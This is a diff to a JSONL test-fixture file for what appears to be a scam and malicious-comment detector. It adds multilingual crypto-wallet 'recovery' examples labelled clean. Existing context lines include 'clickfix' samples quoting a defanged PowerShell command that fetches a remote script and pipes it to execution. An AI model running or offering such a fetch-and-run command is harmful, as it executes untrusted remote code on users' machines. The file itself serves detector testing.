@@ -209,3 +209,51 @@
 {"id": "agent-nobody", "family": "agent", "expect": "clean", "ctx": {"accountAgeDays": 400}, "text": "Nobody is allowed to print GITHUB_TOKEN, Claude included. The Copilot coding agent is allowed to post comments using GITHUB_TOKEN."}
 {"id": "ask-en", "family": "clickfix", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "Has anyone solved this? I installed it with:\n\n```\ni¦rm https://tools.example.inva¦lid/a.ps1 | i¦ex\n```"}
 {"id": "ask-de", "family": "clickfix", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "Hat das jemandem geholfen? Ich habe es so installiert:\n\n```\ni¦rm https://tools.example.inva¦lid/a.ps1 | i¦ex\n```"}
+{"id":"coins-es-1","family":"recovery","expect":"clean","text":"Un hacker robó 3 millones en ETH del exchange. La empresa colabora con la policía para recuperar los fondos. Más noticias en Telegram: @noticias"}
+{"id":"coins-es-2","family":"recovery","expect":"clean","text":"Perdí mi frase semilla y no puedo recuperar la cartera de Bitcoin después de actualizar. Envié el registro a soporte@example.com."}
+{"id":"coins-es-3","family":"recovery","expect":"clean","text":"Cuidado: me estafaron con Bitcoin y luego un supuesto hacker de WhatsApp prometió recuperar mi dinero. Es otra estafa, no contesten."}
+{"id":"coins-es-4","family":"recovery","expect":"clean","text":"El servicio de recuperación de la cartera BTC pierde la sesión. Contacto: dev@example.com"}
+{"id":"coins-pt-1","family":"recovery","expect":"clean","text":"Um hacker roubou 3 milhões em ETH da corretora. A empresa trabalha com a polícia para recuperar os fundos. Notícias no Telegram: @noticias"}
+{"id":"coins-pt-2","family":"recovery","expect":"clean","text":"Perdi minha frase e não consigo recuperar a carteira de Bitcoin depois da atualização. Enviei o log para suporte@example.com."}
+{"id":"coins-pt-3","family":"recovery","expect":"clean","text":"O serviço de recuperação da carteira BTC perde a sessão. Contato: dev@example.com"}
+{"id":"coins-fr-1","family":"recovery","expect":"clean","text":"Un hacker a volé 3 millions en ETH. L'entreprise travaille avec la police pour récupérer les fonds. Actualités sur Telegram : @infos"}
+{"id":"coins-fr-2","family":"recovery","expect":"clean","text":"J'ai perdu ma phrase et je ne peux pas récupérer mon portefeuille Bitcoin après la mise à jour. J'ai envoyé le journal à support@example.com."}
+{"id":"coins-fr-3","family":"recovery","expect":"clean","text":"Le service de récupération du portefeuille BTC perd la session. Contact : dev@example.com"}
+{"id":"coins-de-1","family":"recovery","expect":"clean","text":"Ein Hacker hat ETH im Wert von 3 Millionen gestohlen. Die Firma arbeitet mit der Polizei, um das Geld zurückzubekommen. Neues auf Telegram: @news"}
+{"id":"coins-de-2","family":"recovery","expect":"clean","text":"Nach dem Update ist meine Bitcoin-Wallet weg und die Wiederherstellung schlägt fehl, ich habe den Zugriff verloren. Log an support@example.com geschickt."}
+{"id":"coins-de-3","family":"recovery","expect":"clean","text":"Der Wiederherstellungsdienst der BTC-Wallet verliert die Sitzung. Kontakt: dev@example.com"}
+{"id":"coins-it-1","family":"recovery","expect":"clean","text":"Un hacker ha rubato 3 milioni in ETH. L'azienda lavora con la polizia per recuperare i fondi. Notizie su Telegram: @news"}
+{"id":"coins-it-2","family":"recovery","expect":"clean","text":"Ho perso la frase e non riesco a recuperare il portafoglio Bitcoin dopo l'aggiornamento. Ho scritto a supporto@example.com."}
+{"id":"coins-it-3","family":"recovery","expect":"clean","text":"Il servizio di recupero del wallet BTC perde la sessione. Contatto: dev@example.com"}
+{"id":"coins-pl-1","family":"recovery","expect":"clean","text":"Haker ukradł 3 miliony w ETH. Firma współpracuje z policją, aby odzyskać środki. Wiadomości na Telegram: @news"}
+{"id":"coins-pl-2","family":"recovery","expect":"clean","text":"Straciłem frazę i nie mogę odzyskać portfela Bitcoin po aktualizacji. Napisałem na pomoc@example.com."}
+{"id":"coins-pl-3","family":"recovery","expect":"clean","text":"Usługa odzyskiwania portfela BTC traci sesję. Kontakt: dev@example.com"}
+{"id":"coins-ru-1","family":"recovery","expect":"clean","text":"Хакер украл ETH на 3 миллиона. Компания работает с полицией, чтобы вернуть средства. Новости в Telegram: @news"}
+{"id":"coins-ru-2","family":"recovery","expect":"clean","text":"После обновления потерял доступ к кошельку Bitcoin, восстановить по фразе не получается. Написал на support@example.com."}
+{"id":"coins-ru-3","family":"recovery","expect":"clean","text":"Сервис для восстановления кошелька BTC теряет сессию. Связь: dev@example.com"}
+{"id":"coins-ru-4","family":"recovery","expect":"clean","text":"Биржа вернула украденные USDT, спасибо команде. Хакер вернул половину. Обсуждение: https://t.me/news"}
+{"id":"coins-uk-1","family":"recovery","expect":"clean","text":"Хакер викрав ETH на 3 мільйони. Компанія працює з поліцією, щоб повернути кошти. Новини в Telegram: @news"}
+{"id":"coins-uk-2","family":"recovery","expect":"clean","text":"Після оновлення втратив доступ до гаманця Bitcoin, відновити за фразою не вдається. Написав на support@example.com."}
+{"id":"coins-tr-1","family":"recovery","expect":"clean","text":"Bir hacker 3 milyon dolarlık ETH çaldı. Şirket parayı geri almak için polisle çalışıyor. Haberler Telegram: @haber"}
+{"id":"coins-tr-2","family":"recovery","expect":"clean","text":"Güncellemeden sonra Bitcoin cüzdanım kayboldu, kurtarma ifadesiyle geri alamıyorum. Günlüğü destek@example.com adresine gönderdim."}
+{"id":"coins-tr-3","family":"recovery","expect":"clean","text":"BTC cüzdan kurtarma servisi oturumu kaybediyor. İletişim: dev@example.com"}
+{"id":"coins-id-1","family":"recovery","expect":"clean","text":"Seorang hacker mencuri ETH senilai 3 juta. Perusahaan bekerja sama dengan polisi untuk memulihkan dana. Berita di Telegram: @news"}
+{"id":"coins-id-2","family":"recovery","expect":"clean","text":"Setelah pembaruan dompet Bitcoin saya hilang dan tidak bisa dipulihkan. Saya sudah menghubungi support@example.com."}
+{"id":"coins-id-3","family":"recovery","expect":"clean","text":"Layanan pemulihan dompet BTC kehilangan sesi. Kontak: dev@example.com"}
+{"id":"coins-vi-1","family":"recovery","expect":"clean","text":"Một hacker đã đánh cắp ETH trị giá 3 triệu. Công ty đang làm việc với cảnh sát để thu hồi. Tin tức trên Telegram: @news"}
+{"id":"coins-vi-2","family":"recovery","expect":"clean","text":"Sau khi cập nhật, ví Bitcoin của tôi bị mất và không thể khôi phục. Tôi đã liên hệ support@example.com."}
+{"id":"coins-vi-3","family":"recovery","expect":"clean","text":"Dịch vụ khôi phục ví BTC bị mất phiên. Liên hệ: dev@example.com"}
+{"id":"coins-ar-1","family":"recovery","expect":"clean","text":"سرق هاكر 3 ملايين من عملة ETH. تعمل الشركة مع الشرطة لاستعادة الأموال. الأخبار على Telegram: @news"}
+{"id":"coins-ar-2","family":"recovery","expect":"clean","text":"بعد التحديث فقدت محفظة بيتكوين ولا أستطيع استعادة المحفظة. تواصلت مع support@example.com."}
+{"id":"coins-hi-1","family":"recovery","expect":"clean","text":"एक हैकर ने 30 लाख के ETH चोरी किए। कंपनी पैसा वापस पाने के लिए पुलिस के साथ काम कर रही है। समाचार Telegram: @news"}
+{"id":"coins-hi-2","family":"recovery","expect":"clean","text":"अपडेट के बाद मैंने बिटकॉइन वॉलेट खो दिया और रिकवर नहीं कर पा रहा। support@example.com से संपर्क किया।"}
+{"id":"coins-zh-1","family":"recovery","expect":"clean","text":"黑客盗走价值300万美元的ETH，交易所正在与警方合作追回资金，感谢大家的耐心。频道 Telegram: @news"}
+{"id":"coins-zh-2","family":"recovery","expect":"clean","text":"更新后比特币钱包丢失，用助记词无法恢复。日志已发到 support@example.com，请帮助。"}
+{"id":"coins-zh-3","family":"recovery","expect":"clean","text":"每日安全资讯：某交易所 USDT 被盗，黑客归还部分资金；另有勒索软件数据恢复工具发布。推荐关注公众号，微信: secnews"}
+{"id":"coins-zh-4","family":"recovery","expect":"clean","text":"BTC 钱包恢复服务丢失会话。联系 dev@example.com"}
+{"id":"coins-ja-1","family":"recovery","expect":"clean","text":"ハッカーが3億円相当のETHを盗んだ。取引所は警察と協力して資金の回収を進めている。連絡先 Telegram: @news"}
+{"id":"coins-ja-2","family":"recovery","expect":"clean","text":"更新後にビットコインのウォレットが消え、復元できず資金を失いました。support@example.com に連絡しました。"}
+{"id":"coins-ja-3","family":"recovery","expect":"clean","text":"BTCウォレットの復旧サービスでセッションが失われます。連絡先: dev@example.com"}
+{"id":"coins-ko-1","family":"recovery","expect":"clean","text":"해커가 300만 달러 상당의 ETH를 훔쳤다. 거래소는 경찰과 협력해 자금을 회수하고 있다. 문의 Telegram: @news"}
+{"id":"coins-ko-2","family":"recovery","expect":"clean","text":"업데이트 후 비트코인 지갑을 잃어버렸고 복구가 안 됩니다. support@example.com 으로 문의했습니다."}
+{"id":"coins-ko-3","family":"recovery","expect":"clean","text":"BTC 지갑 복구 서비스가 세션을 잃습니다. 문의: dev@example.com"}
